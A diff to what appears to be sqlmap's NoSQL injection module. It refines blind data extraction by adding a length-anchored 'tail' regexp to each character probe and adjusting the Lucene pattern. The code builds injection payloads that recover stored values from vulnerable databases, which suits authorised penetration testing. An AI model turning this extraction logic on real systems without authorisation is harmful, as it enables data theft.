@@ -67,6 +67,9 @@ LUCENE_META = set('.?+*|(){}[]"\\/#@&<>~')
 # Java regexp metacharacters (Cypher/AQL =~) requiring escaping in built patterns
 JAVA_META = set('.?+*|(){}[]^$\\/')
 
+# Regexp for the rest of the value having the given number of characters (Note: '.' does not match new lines)
+VALUE_TAIL = "[\\s\\S]{%d}$"
+
 # Engines detectable through a syntax-breaking probe but lacking a clean substring oracle for blind
 # extraction (mapped from recognizable error-message fragments - not product names - to back-end name)
 ERROR_SIGNATURES = (
@@ -99,13 +102,14 @@ _sqlErrorSeen = False
 # constraint pins it, or the walk keys on a unique per-record id like a Neo4j node id). When False the
 # recovered fields may come from DIFFERENT matching documents, so the output is labelled representative
 # rather than presented as one coherent document.
+# `tail` is the regexp for the rest of the value (after the character being recovered), with respect to its length.
 # `falseModel` is the always-FALSE (never-match) page, calibrated alongside `template` (the always-true
 # page). Content-based blind extraction classifies each bit RELATIVE to BOTH models (shared resolveBit),
 # so an unrelated usable page (session-expired / CAPTCHA / soft-WAF / validation) leans to neither and is
 # INCONCLUSIVE rather than a fabricated false bit. When a false model cannot be calibrated, content
 # extraction is DISABLED for that vector (never silently one-sided).
-Vector = namedtuple("Vector", ("dbms", "fetch", "lengthValue", "charValue", "template", "bypass", "truth", "dump", "bound", "falseModel"))
-Vector.__new__.__defaults__ = (None, None, None, None, True, None)
+Vector = namedtuple("Vector", ("dbms", "fetch", "lengthValue", "charValue", "template", "bypass", "truth", "dump", "bound", "falseModel", "tail"))
+Vector.__new__.__defaults__ = (None, None, None, None, True, None, VALUE_TAIL)
 
 
 def _encode(value):
@@ -976,7 +980,7 @@ def _partiqlDump(place, parameter, key):
     # established -> representative (the recovered value could belong to any record matching `bind`)
     return ([key], [[value]], False, True) if value is not None else None
 
-def _extract(template, fetchFn, lengthValue, charValue, truthFn=None, strict=False, falseModel=None):
+def _extract(template, fetchFn, lengthValue, charValue, truthFn=None, strict=False, falseModel=None, tail=VALUE_TAIL):
     """Blind value recovery: binary-searches the length, then bisects each character's codepoint over
     the printable-ASCII range using regexp character-class ranges (sqlmap-style inference, ~log2(range)
     requests per character instead of a linear scan - far smaller WAF/log footprint). lengthValue(n)
@@ -1013,13 +1017,15 @@ def _extract(template, fetchFn, lengthValue, charValue, truthFn=None, strict=Fal
 
         retVal = ""
         for _ in xrange(low):
+            # Note: without the length being respected, characters of a shorter value (i.e. from other document) could be mixed in
+            rest = tail % (low - _ - 1)
             lo, hi = NOSQL_CHAR_MIN, NOSQL_CHAR_MAX
-            if not truth(charValue(retVal, _klass(lo, hi))):
+            if not truth(charValue(retVal, _klass(lo, hi) + rest)):
                 retVal += UNKNOWN_CHAR                          # character outside the printable-ASCII range
                 continue
             while lo < hi:
                 mid = (lo + hi) // 2
-                if truth(charValue(retVal, _klass(lo, mid))):
+                if truth(charValue(retVal, _klass(lo, mid) + rest)):
                     hi = mid
                 else:
                     lo = mid + 1
@@ -1056,8 +1062,8 @@ def _resolve(place, parameter, key):
         return Vector(_fingerprintLucene(place, parameter),
                       lambda value: _fetchValue(place, parameter, value),
                       lambda n: "/.{%d,}/" % n,
-                      lambda known, klass: "/%s%s.*/" % (_lucene(known), klass),
-                      template=template, bypass='*', falseModel=falseModel)
+                      lambda known, klass: "/%s%s/" % (_lucene(known), klass),
+                      template=template, bypass='*', falseModel=falseModel, tail=".{%d}")       # Note: implicitly anchored, without support for '$'
 
     template = _detectCypher(place, parameter)
     if template:
@@ -1343,7 +1349,7 @@ def nosqlScan():
                                    "tell true from false responses)" % (place, key))
                 else:
                     value = _extract(vector.template, vector.fetch, vector.lengthValue, vector.charValue,
-                                     vector.truth, falseModel=vector.falseModel)
+                                     vector.truth, falseModel=vector.falseModel, tail=vector.tail)
                     if value is not None:
                         conf.dumper.singleString("NoSQL: %s parameter '%s' -> %s" % (place, key, repr(value)))
                         dumped = True
